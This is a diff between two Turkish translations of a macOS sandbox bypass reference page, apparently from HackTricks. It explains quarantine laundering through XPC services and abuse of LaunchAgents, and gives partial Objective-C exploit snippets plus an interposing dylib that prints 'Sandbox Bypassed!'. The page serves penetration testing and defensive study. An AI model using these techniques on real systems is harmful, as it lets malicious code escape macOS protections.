@@ -1,81 +1,81 @@
-# macOS Sandbox Debug & Bypass
+# <span class="translation-source-anchor" id="macos-sandbox-debug--bypass"></span>macOS Sandbox’ını Hata Ayıklama ve Atlatma
 
 {{#include ../../../../../banners/hacktricks-training.md}}
 
-## Sandbox yükleme süreci
+## <span class="translation-source-anchor" id="sandbox-loading-process"></span>Sandbox yükleme süreci
 
-<figure><img src="../../../../../images/image (901).png" alt=""><figcaption><p>Görsel kaynağı: <a href="http://newosxbook.com/files/HITSB.pdf">http://newosxbook.com/files/HITSB.pdf</a></p></figcaption></figure>
+<figure><img src="../../../../../images/image (901).png" alt=""><figcaption><p>Görsel: <a href="http://newosxbook.com/files/HITSB.pdf">http://newosxbook.com/files/HITSB.pdf</a></p></figcaption></figure>
 
-Önceki görselde, **`com.apple.security.app-sandbox`** entitlement'ına sahip bir uygulama çalıştırıldığında **sandbox'ın nasıl yüklendiği** görülebilir.
+Önceki görselde, **sandbox’ın nasıl yükleneceği** , **`com.apple.security.app-sandbox`** yetkisine sahip bir uygulama çalıştırıldığında gözlemlenebilir.
 
-Derleyici, `/usr/lib/libSystem.B.dylib` dosyasını binary'ye bağlar.
+Derleyici, `/usr/lib/libSystem.B.dylib` dosyasını ikili dosyaya bağlar.
 
-Ardından **`libSystem.B`**, **`xpc_pipe_routine`** uygulamanın entitlement'larını **`securityd`**'ye gönderene kadar çeşitli fonksiyonları çağırır. Securityd, sürecin sandbox içine alınması gerekip gerekmediğini denetler ve gerekiyorsa süreci sandbox içine alır.\
-Son olarak, **`__sandbox_ms`** çağrısıyla sandbox etkinleştirilir; bu fonksiyon da **`__mac_syscall`**'ı çağırır.<sup>[[1]](#references)[[3]](#references)</sup>
+Ardından, **`libSystem.B`** , **`securityd`**’ye uygulamanın yetkilerini gönderen **`xpc_pipe_routine`** çağrılana kadar çeşitli işlevleri çağırır. Securityd, sürecin sandbox içinde karantinaya alınması gerekip gerekmediğini denetler ve gerekiyorsa süreci karantinaya alır.\
+Son olarak, **`__sandbox_ms`** çağrısıyla sandbox etkinleştirilir; bu da **`__mac_syscall`**’ı çağırır.<sup>[[1]](#references)[[3]](#references)</sup>
 
-## Olası Bypass'lar
+## <span class="translation-source-anchor" id="possible-bypasses"></span>Olası Atlatma Yöntemleri
 
-### Quarantine attribute'u bypass etme
+### <span class="translation-source-anchor" id="bypassing-quarantine-attribute"></span>Karantina özniteliğini atlatma
 
-**Sandboxed süreçler tarafından oluşturulan dosyalara**, sandbox'tan kaçışları önlemek için **quarantine attribute'u** eklenir: Yeni bir uygulama bırakıp çalıştırmaya kalkarsanız quarantine flag'i bunu engeller. Bu nedenle, **quarantine attribute'u *olmayan* bir dosya veya klasör bırakabilirseniz App Sandbox'tan kaçabilirsiniz** — yalnızca bir `.app` bundle'ı bırakıp `open` ile çalıştırın; çünkü yeni başlatılan süreç sandbox'ınız altında değil, LaunchServices altında çalışır.
+Sandbox içinde çalışan süreçlerin oluşturduğu **dosyalara** , sandbox’tan kaçışları önlemek için **karantina özniteliği** eklenir: yeni bir uygulama bırakıp çalıştırmayı denerseniz, karantina işareti bunu engeller. Bu nedenle, **karantina özniteliği *olmadan* bir dosya veya klasör bırakabilirseniz App Sandbox’tan kaçabilirsiniz** — yalnızca bir `.app` paketi bırakıp `open` ile başlatın; çünkü yeni başlatılan süreç sandbox’ınız altında değil, LaunchServices altında çalışır.
 
-**Quarantine uygulanmamış bir dosya bırakmanın** güvenilir yolu, **başka bir süreçten sizin için dosyayı oluşturmasını istemektir**. Mickey Jin'in [**A New Era of macOS Sandbox Escapes**](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) yazısında belgelendiği üzere, **App Sandbox** bırakılan dosyaları quarantine ile işaretlerken **Service Sandbox** altında çalışan XPC servisleri bunu yapmaz. Bu nedenle, kimlik doğrulaması gerektirmeyen çeşitli XPC servisleri "quarantine laundering" için bir primitive olarak kullanılabilir:<sup>[[4]](#references)</sup>
+**Karantinasız bir dosya bırakmanın** güvenilir yolu, **dosyayı sizin için oluşturmasını başka bir süreçten istemektir**. Mickey Jin’in [**macOS Sandbox Kaçışlarında Yeni Bir Dönem**](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) başlıklı yazısında belgelendiği üzere, **App Sandbox** bırakılan dosyaları karantinaya alırken, **Service Sandbox altında çalışan XPC hizmetleri bunu yapmaz**. Bu nedenle, kimlik doğrulaması gerektirmeyen çeşitli XPC hizmetleri “karantina aklama” için bir araç olarak kullanılabilir:<sup>[[4]](#references)</sup>
 
-- **CVE-2023-27944** (`TrialArchivingService`) ve **CVE-2023-32414** (`ArchiveService`): Sandboxed bir uygulamanın gönderdiği arşivi, **çıkarılan içeriğe quarantine xattr'ını taşımadan** istenen konuma çıkarır.
-- **CVE-2023-42977** (`PerfPowerServicesSignpostReader`): `submitSignpostDataWithConfig:` içindeki path traversal, **quarantine olmadan rastgele dizinler oluşturmayı** sağlıyordu; bu, container dışındaki tüm `.app` bundle yapısını oluşturmak için yeterlidir.
-- **CVE-2024-27864** (`diskimagescontroller.xpc`): Quarantine uygulanmış bir DMG'yi **çıkan cihaza quarantine uygulamadan** bağlar; böylece bağlanan volume'daki uygulamalar çalıştırılabilir.
+- **CVE-2023-27944** (`TrialArchivingService`) ve **CVE-2023-32414** (`ArchiveService`): Sandbox içindeki bir uygulamanın ilettiği arşivi seçilen konuma çıkarır ve çıkarılan içeriğe **karantina xattr özniteliğini aktarmaz** .
+- **CVE-2023-42977** (`PerfPowerServicesSignpostReader`): `submitSignpostDataWithConfig:` içindeki yol geçişi güvenlik açığı, **karantinasız olarak rastgele dizinler oluşturulmasına** olanak tanıdı; bu da kapsayıcının dışında eksiksiz bir `.app` paketi dizin yapısı oluşturmak için yeterlidir.
+- **CVE-2024-27864** (`diskimagescontroller.xpc`): Karantinaya alınmış bir DMG’yi bağlar, ancak **oluşan aygıtı karantinaya almaz**; böylece bağlı birimdeki uygulamalar başlatılabilir.
 
 > [!TIP]
-> Çıkarma işlemi genellikle **çalıştırılabilir izin bitini kaldırır**. CVE-2023-27944'te kullanılan geçici çözüm, bundle'ın ana executable'ı olarak mevcut, imzalı bir sistem binary'sine (ör. `/System/Library/CoreServices/Automator Application Stub`) bir **symlink** yerleştirmekti; böylece bırakılan dosyada `+x` izni gerekmeden çalıştırılabilir durumda kalıyordu.
+> Çıkarma işlemi genellikle **çalıştırılabilir izin bitini kaldırır**. CVE-2023-27944’te kullanılan geçici çözüm, paketinin ana çalıştırılabilir dosyası olarak mevcut, imzalı bir sistem ikili dosyasına (ör. `/System/Library/CoreServices/Automator Application Stub`) işaret eden bir **sembolik bağlantı** yerleştirmekti. Böylece bırakılan dosyaya `+x` izni vermek gerekmeden başlatılabilir.
 
 > [!CAUTION]
-> Bunun işe yaramasının nedeni, denetimin **çalıştırılan öğenin flag'i** üzerinden yapılmasıdır: *"Finder veya GUI üzerinden bir uygulama ya da başka bir executable code çalıştırıldığında macOS, yüklemeden önce quarantine flag'ini denetler"* ve ancak bundan sonra *"tam 'ilk çalıştırma' güvenlik denetimleri için Gatekeeper'a devredilir"* ([Explainer: Quarantine](https://eclecticlight.co/2021/12/11/explainer-quarantine/)). Çalıştırdığınız bundle'da flag yoksa Gatekeeper denetimi de yapılmaz — yukarıdaki CVE'lerin sağladığı primitive tam olarak budur.<sup>[[5]](#references)</sup>
+> Bunun işe yaramasının nedeni, denetimin **başlatılan öğenin işaretine** göre yapılmasıdır: *“Bir uygulama veya başka bir çalıştırılabilir kod Finder’dan ya da grafik kullanıcı arayüzünden çalıştırıldığında, macOS yüklemeden önce karantina işaretini denetler”*, ve ancak bundan sonra *“tam ‘ilk çalıştırma’ güvenlik denetimleri için Gatekeeper’a devredilir”* ([Karantina açıklaması](https://eclecticlight.co/2021/12/11/explainer-quarantine/)). Başlattığınız pakette işaret yoksa Gatekeeper denetimi de yok demektir — yukarıdaki CVE’lerin sağladığı imkân tam olarak budur.<sup>[[5]](#references)</sup>
 >
-> `.app` bundle'ının çalıştırılması için önceden izin verilmişse (üzerinde "authorized to run" flag'ine sahip bir quarantine xattr varsa), bunu da kötüye kullanabilirsiniz... ancak artık bazı ayrıcalıklı TCC izinlerine sahip değilseniz **`.app`** bundle'larının içine yazamazsınız; sandbox içinde bu izinlere sahip olmazsınız.
+> Bir `.app` paketi çalıştırılmak üzere zaten yetkilendirilmişse (üzerinde “çalıştırma yetkisi verildi” işaretli bir karantina xattr özniteliği varsa), onu da kötüye kullanabilirsiniz... ancak artık bazı ayrıcalıklı TCC izinlerine sahip olmadığınız sürece **`.app`** paketlerinin içine yazamazsınız (sandbox içindeyken bu izinlere sahip olmazsınız).
 
-### Open işlevselliğini kötüye kullanma
+### <span class="translation-source-anchor" id="abusing-open-functionality"></span>Open işlevini kötüye kullanma
 
-[**Word sandbox bypass'ın son örneklerinde**](macos-office-sandbox-bypasses.md#word-sandbox-bypass-via-login-items-and-.zshenv), **`open`** CLI işlevselliğinin sandbox'ı bypass etmek için nasıl kötüye kullanılabileceği görülebilir.
+[**Word korumalı alanını aşmaya yönelik son örneklerde**](macos-office-sandbox-bypasses.md#word-sandbox-bypass-via-login-items-and-.zshenv), **`open`** CLI işlevinin korumalı alanı aşmak için nasıl kötüye kullanılabileceği görülebilir.
 
 
 {{#ref}}
 macos-office-sandbox-bypasses.md
 {{#endref}}
 
-### Launch Agent'lar/Daemon'lar
+### <span class="translation-source-anchor" id="launch-agentsdaemons"></span>Launch Agent'lar/Daemon'lar
 
-Bir uygulamanın **sandboxed olması amaçlanmış** olsa bile (`com.apple.security.app-sandbox`), örneğin **LaunchAgent**'tan (`~/Library/LaunchAgents`) çalıştırılırsa sandbox'ı bypass etmek mümkündür.\
-[**Bu yazıda**](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818) açıklandığı üzere, sandboxed bir uygulamayla persistence elde etmek istiyorsanız uygulamayı LaunchAgent olarak otomatik çalışacak şekilde ayarlayabilir ve belki de DyLib environment variable'ları aracılığıyla kötü amaçlı kod enjekte edebilirsiniz.<sup>[[6]](#references)</sup>
+Bir uygulamanın **korumalı alanda çalışması amaçlanmış** olsa bile (`com.apple.security.app-sandbox`), örneğin **bir LaunchAgent'tan çalıştırılırsa** (`~/Library/LaunchAgents`) korumalı alanı aşmak mümkündür.\
+[**Bu yazıda**](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818) açıklandığı üzere, korumalı alanda çalışan bir uygulamayla kalıcılık sağlamak istiyorsanız, uygulamanın LaunchAgent olarak otomatik çalışmasını sağlayabilir ve belki DyLib ortam değişkenleri aracılığıyla kötü amaçlı kod enjekte edebilirsiniz.<sup>[[6]](#references)</sup>
 
-### Auto Start konumlarını kötüye kullanma
+### <span class="translation-source-anchor" id="abusing-auto-start-locations"></span>Otomatik Başlatma Konumlarını Kötüye Kullanma
 
-Sandboxed bir süreç, **daha sonra sandboxed olmayan bir uygulamanın binary'yi çalıştıracağı** bir konuma **yazabiliyorsa**, binary'yi oraya **bırakarak sandbox'tan kaçabilir**. Bu tür konumlara iyi örnekler: `~/Library/LaunchAgents` veya `/System/Library/LaunchDaemons`.
+Korumalı alandaki bir işlem, **yazma** iznine sahip olduğu bir konuma **daha sonra korumalı alan dışında çalışan bir uygulamanın ikili dosyayı çalıştıracağı** şekilde erişebiliyorsa, ikili dosyayı oraya **yerleştirerek** korumalı alandan çıkabilir. Bu tür konumlara `~/Library/LaunchAgents` ve `/System/Library/LaunchDaemons` iyi örneklerdir.
 
-Bunun için **2 adım** gerekebilir: **Daha izin verici bir sandbox'a** (`file-read*`, `file-write*`) sahip bir süreçten, kodunuzu çalıştırmasını isteyin; bu kod da **sandbox dışında çalıştırılacağı** bir konuma yazma işlemini gerçekleştirsin.
+Bunun için **2 adım** bile gerekebilir: Kodunuzu çalıştırıp onu **korumalı alan dışında çalıştırılacağı** bir konuma yazacak bir işlemi, **daha izin verici bir korumalı alanla** (`file-read*`, `file-write*`) çalıştırmak.
 
-**Auto Start konumları** hakkındaki bu sayfaya göz atın:
+**Otomatik Başlatma konumları** hakkında bu sayfaya göz atın:
 
 
 {{#ref}}
 ../../../../macos-auto-start-locations.md
 {{#endref}}
 
-### Diğer süreçleri kötüye kullanma
+### <span class="translation-source-anchor" id="abusing-other-processes"></span>Diğer işlemleri kötüye kullanma
 
-Sandboxed süreçten, daha az kısıtlayıcı sandbox'larda (ya da hiç sandbox olmadan) çalışan **diğer süreçleri ele geçirebiliyorsanız**, onların sandbox'larına geçerek kaçabilirsiniz:
+Korumalı alandaki bir işlemden, daha az kısıtlayıcı korumalı alanlarda (veya hiç korumalı alan olmadan) çalışan **diğer işlemleri ele geçirebilirseniz** , onların korumalı alanlarından çıkabilirsiniz:
 
 
 {{#ref}}
 ../../../macos-proces-abuse/
 {{#endref}}
 
-### Kullanılabilir System ve User Mach servisleri
+### <span class="translation-source-anchor" id="available-system-and-user-mach-services"></span>Kullanılabilir Sistem ve Kullanıcı Mach hizmetleri
 
-Sandbox ayrıca `application.sb` profilinde tanımlanan XPC aracılığıyla belirli **Mach servisleriyle** iletişim kurmaya izin verir. Bu servislerden birini **kötüye kullanabilirseniz**, **sandbox'tan kaçabilirsiniz**.
+Korumalı alan, `application.sb` profilinde tanımlanan XPC aracılığıyla belirli **Mach hizmetleriyle** iletişime izin verir. Bu hizmetlerden birini **kötüye kullanabilirseniz** , **korumalı alandan çıkabilirsiniz**.
 
-[Bu yazıda](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) belirtildiği üzere, Mach servisleri hakkındaki bilgiler `/System/Library/xpc/launchd.plist` dosyasında tutulur. Bu dosyada `<string>System</string>` ve `<string>User</string>` aramaları yaparak tüm System ve User Mach servislerini bulmak mümkündür.<sup>[[4]](#references)</sup>
+[Bu incelemede](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) belirtildiği gibi, Mach hizmetleriyle ilgili bilgiler `/System/Library/xpc/launchd.plist` dosyasında saklanır. Dosyada `<string>System</string>` ve `<string>User</string>` aranarak tüm Sistem ve Kullanıcı Mach hizmetleri bulunabilir.<sup>[[4]](#references)</sup>
 
-Ayrıca, `bootstrap_look_up` çağrısı yaparak bir Mach servisinin sandboxed uygulama tarafından kullanılabilir olup olmadığını denetlemek mümkündür:
+Ayrıca, `bootstrap_look_up` çağrısı yaparak bir Mach hizmetinin korumalı alandaki bir uygulama tarafından kullanılabilir olup olmadığını kontrol edebilirsiniz:
 
 ```objectivec
 void checkService(const char *serviceName) {
@@ -100,32 +100,32 @@ void print_available_xpc(void) {
 }
 ```
 
-### Kullanılabilir PID Mach services
+### <span class="translation-source-anchor" id="available-pid-mach-services"></span>Kullanılabilir PID Mach hizmetleri
 
-Bu Mach services, [bu yazıda sandbox'tan kaçmak için](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) ilk kez kötüye kullanıldı. O zamana kadar, bir uygulamanın ve framework'ünün ihtiyaç duyduğu **tüm XPC services**, uygulamanın PID domain'inde görünür durumdaydı (bunlar, `ServiceType` değeri `Application` olan Mach Services'tir).<sup>[[4]](#references)</sup>
+Bu Mach hizmetleri ilk olarak [bu incelemede korumalı alandan çıkmak](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) için kötüye kullanıldı. O sırada, bir uygulamanın ve çerçevesinin ihtiyaç duyduğu **tüm XPC hizmetleri** uygulamanın PID etki alanında görünürdü (bunlar, `ServiceType` değeri `Application` olan Mach hizmetleridir).<sup>[[4]](#references)</sup>
 
-**Bir PID Domain XPC service ile iletişim kurmak** için, uygulama içinde şu tür bir satırla kaydetmek yeterlidir:
+**Bir PID etki alanı XPC hizmetiyle iletişim kurmak** için, onu uygulama içinde aşağıdaki gibi bir satırla kaydetmek yeterlidir:
 
 ```objectivec
 [[NSBundle bundleWithPath:@“/System/Library/PrivateFrameworks/ShoveService.framework"]load];
 ```
 
-Ayrıca, `System/Library/xpc/launchd.plist` içinde `<string>Application</string>` araması yaparak tüm **Application** Mach servislerini bulmak mümkündür.
+Ayrıca, `System/Library/xpc/launchd.plist` içinde `<string>Application</string>` aranarak tüm **Application** Mach hizmetleri bulunabilir.
 
-Geçerli xpc servislerini bulmanın bir başka yolu da şunlardakileri kontrol etmektir:
+Geçerli XPC hizmetlerini bulmanın bir başka yolu da şuradakileri kontrol etmektir:
 
 ```bash
 find /System/Library/Frameworks -name "*.xpc"
 find /System/Library/PrivateFrameworks -name "*.xpc"
 ```
 
-Bu tekniği kötüye kullanan birkaç örneği [**orijinal yazıda**](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) bulabilirsiniz; aşağıda özetlenmiş bazı örnekler yer alıyor.<sup>[[4]](#references)</sup>
+Bu tekniğin kötüye kullanıldığı çeşitli örnekler [**orijinal incelemede**](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) bulunabilir; aşağıda ise özetlenmiş birkaç örnek verilmiştir.<sup>[[4]](#references)</sup>
 
 #### /System/Library/PrivateFrameworks/StorageKit.framework/XPCServices/storagekitfsrunner.xpc
 
-Bu servis, her XPC bağlantısına her zaman `YES` döndürerek izin verir ve `runTask:arguments:withReply:` yöntemi, rastgele parametrelerle rastgele bir komut çalıştırır.
+Bu hizmet, her XPC bağlantısına her zaman `YES` döndürerek izin verir ve `runTask:arguments:withReply:` yöntemi rastgele parametrelerle rastgele bir komut çalıştırır.
 
-Exploit "şu kadar basitti":
+İstismar «şu kadar basitti»:
 
 ```objectivec
 @protocol SKRemoteTaskRunnerProtocol
@@ -148,11 +148,11 @@ void exploit_storagekitfsrunner(void) {
 
 #### /System/Library/PrivateFrameworks/AudioAnalyticsInternal.framework/XPCServices/AudioAnalyticsHelperService.xpc
 
-Bu XPC service, her zaman `YES` döndürerek tüm istemcilere izin veriyordu ve `createZipAtPath:hourThreshold:withReply:` yöntemi, klasörün yolunu kabul edip onu bir ZIP dosyasına sıkıştırıyordu.
+Bu XPC hizmeti, her zaman `YES` döndürerek tüm istemcilere izin veriyordu ve `createZipAtPath:hourThreshold:withReply:` yöntemi bir klasörün yolunu kabul edip onu ZIP dosyasına sıkıştırıyordu.
 
-Bu nedenle sahte bir uygulama klasör yapısı oluşturup sıkıştırmak, ardından dosyaları çıkarıp çalıştırarak sandbox'tan kaçmak mümkündür; çünkü yeni dosyalarda quarantine attribute bulunmaz.
+Bu nedenle sahte bir uygulama klasörü yapısı oluşturup sıkıştırmak, ardından karantinadan çıkarıp çalıştırarak korumalı alanın dışına çıkmak mümkündür; çünkü yeni dosyalarda karantina özniteliği bulunmaz.
 
-Exploit şu şekildeydi:
+İstismar şöyleydi:
 
 ```objectivec
 @protocol AudioAnalyticsHelperServiceProtocol
@@ -193,9 +193,9 @@ void exploit_AudioAnalyticsHelperService(void) {
 
 #### /System/Library/PrivateFrameworks/WorkflowKit.framework/XPCServices/ShortcutsFileAccessHelper.xpc
 
-Bu XPC servisi, herhangi bir bağlantıyı kabul eden `extendAccessToURL:completion:` yöntemi aracılığıyla XPC istemcisine herhangi bir URL’ye okuma ve yazma erişimi sağlar. XPC servisinde FDA bulunduğundan, bu izinleri kötüye kullanarak TCC’yi tamamen atlatmak mümkündür.
+Bu XPC hizmeti, herhangi bir bağlantıyı kabul eden `extendAccessToURL:completion:` yöntemi aracılığıyla XPC istemcisine rastgele bir URL için okuma ve yazma erişimi sağlar. XPC hizmetinin FDA erişimi olduğundan, bu izinleri kötüye kullanarak TCC'yi tamamen atlatmak mümkündür.
 
-Exploit şu şekildeydi:
+İstismar şöyleydi:
 
 ```objectivec
 @protocol WFFileAccessHelperProtocol
@@ -225,25 +225,25 @@ void expoit_ShortcutsFileAccessHelper(NSString *target) {
 }
 ```
 
-### Statik Derleme ve Dinamik Bağlama
+### <span class="translation-source-anchor" id="static-compiling--dynamically-linking"></span>Statik Derleme ve Dinamik Bağlama
 
-[**Bu araştırma**](https://saagarjha.com/blog/2020/05/20/mac-app-store-sandbox-escape/) Sandbox'ı atlatmanın 2 yolunu keşfetti. Çünkü Sandbox, **libSystem** kütüphanesi yüklendiğinde userland tarafından uygulanır. Bir binary bu kütüphaneyi yüklemekten kaçınabilirse Sandbox'a hiç alınmaz:<sup>[[2]](#references)</sup>
+[**Bu araştırma**](https://saagarjha.com/blog/2020/05/20/mac-app-store-sandbox-escape/), korumalı alanı atlatmanın 2 yolunu ortaya çıkardı. Korumalı alan, **libSystem** kitaplığı yüklendiğinde kullanıcı alanından uygulanır. Bir ikili dosya bu kitaplığın yüklenmesini önleyebilirse korumalı alana hiç alınmaz:<sup>[[2]](#references)</sup>
 
-- Binary **tamamen statik olarak derlenmişse**, bu kütüphaneyi yüklemekten kaçınabilir.
-- **Binary'nin herhangi bir kütüphane yüklemesi gerekmiyorsa** (çünkü linker da libSystem içindedir), libSystem'i yüklemesi gerekmez.
+- İkili dosya **tamamen statik olarak derlenmişse**, bu kitaplığın yüklenmesini önleyebilirdi.
+- **İkili dosyanın herhangi bir kitaplık yüklemesi gerekmiyorsa** (çünkü bağlayıcı da libSystem içindedir), libSystem'i yüklemesi gerekmez.
 
-### Shellcodes
+### <span class="translation-source-anchor" id="shellcodes"></span>Shellcode’lar
 
-ARM64'te **shellcode'ların bile** `libSystem.dylib` ile bağlanması gerektiğini unutmayın:
+ARM64'te **kabuk kodlarının bile** `libSystem.dylib`'e bağlanması gerektiğini unutmayın:
 
 ```bash
 ld -o shell shell.o -macosx_version_min 13.0
 ld: dynamic executables or dylibs must link with libSystem.dylib for architecture arm64
 ```
 
-### Devralınmayan kısıtlamalar
+### <span class="translation-source-anchor" id="not-inherited-restrictions"></span>Devralınmayan kısıtlamalar
 
-**[Bu yazının bonus bölümünde](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)** açıklandığı gibi, aşağıdaki gibi bir sandbox kısıtlaması:<sup>[[4]](#references)</sup>
+**[Bu yazının bonus bölümünde](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)** açıklandığı gibi, şu tür bir korumalı alan kısıtlaması:<sup>[[4]](#references)</sup>
 
 ```
 (version 1)
@@ -251,7 +251,7 @@ ld: dynamic executables or dylibs must link with libSystem.dylib for architectur
 (deny file-write* (literal "/private/tmp/sbx"))
 ```
 
-örneğin yeni bir process çalıştırılarak bypass edilebilir:
+örneğin şu komutu çalıştıran yeni bir süreçle aşılabilir:
 
 ```bash
 mkdir -p /tmp/poc.app/Contents/MacOS
@@ -260,13 +260,13 @@ chmod +x /tmp/poc.app/Contents/MacOS/poc
 open /tmp/poc.app
 ```
 
-Ancak elbette, bu yeni süreç üst süreçten entitlements veya ayrıcalıklar devralmaz.
+Ancak elbette bu yeni süreç, üst süreçteki yetkilendirme haklarını veya ayrıcalıkları devralmaz.
 
-### Spawn attributes ile devralınan sandbox'ı değiştirme (eski macOS sürümleri)
+### <span class="translation-source-anchor" id="replacing-an-inherited-sandbox-with-spawn-attributes-older-macos"></span>Devralınan korumalı alanı süreç başlatma öznitelikleriyle değiştirme (eski macOS)
 
-Normal bir `posix_spawn()` çocuğu, üst sürecinin sandbox'ını devralır. Şubat 2026 düzeltmesinden önceki macOS sürümlerinde sandbox'lı bir üst süreç, `posix_spawnattr_setmacpolicyinfo_np()` aracılığıyla `Sandbox` MAC policy'ye bunun yerine **yerleşik bir profil adı** iletebiliyordu. Böylece çocuk, üst sürecin kısıtlamaları yerine bu profili alıyordu. Yerleşik `no-network` profili kullanıcının home dizinine erişime hâlâ izin veriyordu; bu nedenle `/bin/bash` gibi bir çocuk, App Sandbox üst sürecinin erişemediği dosyalar üzerinde işlem yapabiliyordu. Bu, ayrı bir servisin süreci başlattığı [LaunchServices `open` yöntemi](#not-inherited-restrictions) ile aynı değildir. Genel girdi yoluna ilişkin bilgi için [MACF policy'ye özgü spawn attributes](../../macos-macf-mandatory-access-control-framework.md#policy-specific-spawn-attributes-as-a-macf-input) bölümüne bakın.<sup>[[7]](#references)</sup>
+Normal bir `posix_spawn()` alt süreci, üst sürecinin korumalı alanını devralır. Şubat 2026 düzeltmesinden önceki macOS derlemelerinde, korumalı alandaki bir üst süreç bunun yerine `posix_spawnattr_setmacpolicyinfo_np()` aracılığıyla `Sandbox` MAC politikasına **yerleşik bir profil adı** iletebilirdi. Bunun ardından alt süreç, üst sürecin kısıtlamaları *yerine* bu profili alırdı. Yerleşik `no-network` profili kullanıcının ana dizinine erişime yine de izin veriyordu; bu nedenle `/bin/bash` gibi bir alt süreç, App Sandbox içindeki üst sürecin erişemediği dosyalar üzerinde işlem yapabiliyordu. Bu, süreci ayrı bir hizmetin başlattığı [LaunchServices `open` yolundan](#not-inherited-restrictions) farklıdır. Genel girdi yolunu görmek için [MACF politikasına özgü süreç başlatma öznitelikleri](../../macos-macf-mandatory-access-control-framework.md#policy-specific-spawn-attributes-as-a-macf-input) bölümüne bakın.<sup>[[7]](#references)</sup>
 
-Bu sınırı **etkilenen, izole edilmiş bir macOS host'unda** test etmek için, uygulama container'ının dışındaki home dizininde zararsız bir canary oluşturun. Aynı çocuğu önce normal `posix_spawn()` ile, sonra `no-network` seçen bir Sandbox spawn-attribute blob'u ile zaten sandbox'lı bir üst süreçten başlatın; çocuğun canary'yi okuyup okuyamadığını karşılaştırın. Aşağıdaki parça, Siguza'nın [örnek launcher'ındaki](https://gist.github.com/Siguza/e9e6e2387b11ee5aec1b1c27c60d43ec) private `sandbox_spawnattr_t` tanımını ve fonksiyon bildirimlerini kullanır. Bunu bir test uygulamasına entegre ederken normal hata işleme kodu ekleyin.<sup>[[7]](#references)[[8]](#references)</sup>
+Sınırı **etkilenmiş, yalıtılmış bir macOS ana makinesinde** test etmek için uygulama kapsayıcısının dışında, ana dizinde zararsız bir kanarya dosyası oluşturun. Aynı alt süreci önce sıradan `posix_spawn()` ile, ardından `no-network` seçen bir Sandbox spawn öznitelik bloğuyla, zaten sandbox içinde olan bir üst süreçten çalıştırın; alt sürecin kanarya dosyasını okuyup okuyamadığını karşılaştırın. Aşağıdaki kod parçası, Siguza'nın [örnek başlatıcısındaki](https://gist.github.com/Siguza/e9e6e2387b11ee5aec1b1c27c60d43ec) özel `sandbox_spawnattr_t` tanımını ve işlev bildirimlerini kullanır. Bunu bir test uygulamasına entegre ederken olağan hata işleme mekanizmalarını ekleyin.<sup>[[7]](#references)[[8]](#references)</sup>
 
 ```c
 sandbox_spawnattr_t sb;
@@ -281,11 +281,11 @@ int err = posix_spawn(&pid, "/bin/bash", NULL, &attr, argv, environ);
 if (!err) waitpid(pid, NULL, 0);
 ```
 
-Başarılı bir `posix_spawn()` dönüşü, sandbox'tan çıkıldığını kanıtlamaz: **alt sürecin etkin dosya erişimini** sıradan alt süreç için geçerli temel durumla karşılaştırın. Yamalanmış sistemler, sandbox içindeki bir çağıranın istediği yerleşik profili, çağıranın özel `com.apple.private.security.sandbox-spawnattrs` entitlement'ı yoksa reddeder. Bu tarihsel davranışı güncel bir bypass olarak değerlendirmeyin.<sup>[[7]](#references)</sup>
+`posix_spawn()` çağrısının başarılı dönmesi, sandbox'tan çıkıldığının kanıtı değildir: **alt sürecin etkin dosya erişimini** sıradan alt süreç temel çizgisiyle karşılaştırın. Yamalanmış sistemler, özel `com.apple.private.security.sandbox-spawnattrs` yetkisi yoksa, sandbox içindeki bir çağıranın istediği yerleşik profili reddeder. Bu tarihsel davranışı güncel bir atlatma yöntemi olarak değerlendirmeyin.<sup>[[7]](#references)</sup>
 
-### Entitlements
+### <span class="translation-source-anchor" id="entitlements"></span>Yetkiler
 
-Bir uygulama belirli bir **entitlement**'a sahip olsa bile bazı **eylemlerin** sandbox tarafından **izinli olabileceğini** unutmayın; örneğin:
+Bir uygulama belirli bir **yetkiye** sahipse, bazı **eylemlerin** **Sandbox tarafından izinli olabileceğini** unutmayın; örneğin:
 
 ```scheme
 (when (entitlement "com.apple.security.network.client")
@@ -297,16 +297,16 @@ Bir uygulama belirli bir **entitlement**'a sahip olsa bile bazı **eylemlerin** 
              [...]
 ```
 
-### Interposting Bypass
+### <span class="translation-source-anchor" id="interposting-bypass"></span>Interposing ile atlatma
 
-**Interposting** hakkında daha fazla bilgi için şuraya bakın:
+**Interposing** hakkında daha fazla bilgi için şunlara bakın:
 
 
 {{#ref}}
 ../../../macos-proces-abuse/macos-function-hooking.md
 {{#endref}}
 
-#### Sandbox'ı önlemek için `_libsecinit_initializer`'a Interpost uygulama
+#### <span class="translation-source-anchor" id="interpost-_libsecinit_initializer-to-prevent-the-sandbox"></span>Sandbox'ı önlemek için `_libsecinit_initializer` üzerinde interposing uygulayın
 
 ```c
 // gcc -dynamiclib interpose.c -o interpose.dylib
@@ -332,7 +332,7 @@ _libsecinit_initializer called
 Sandbox Bypassed!
 ```
 
-#### Sandbox'ı engellemek için `__mac_syscall`'e interpose et
+#### <span class="translation-source-anchor" id="interpost-__mac_syscall-to-prevent-the-sandbox"></span>Sandbox'ı önlemek için `__mac_syscall` üzerinde interposing uygulayın
 
 ```c:interpose.c
 // gcc -dynamiclib interpose.c -o interpose.dylib
@@ -378,9 +378,9 @@ __mac_syscall invoked. Policy: Sandbox, Call: 4
 Sandbox Bypassed!
 ```
 
-### lldb ile Sandbox'ı debug etme ve bypass etme
+### <span class="translation-source-anchor" id="debug--bypass-sandbox-with-lldb"></span>lldb ile Sandbox'ta hata ayıklama ve Sandbox'ı atlatma
 
-Sandbox'a alınması gereken bir uygulama derleyelim:
+Sandbox içinde olması gereken bir uygulama derleyelim:
 
 {{#tabs}}
 {{#tab name="sand.c"}}
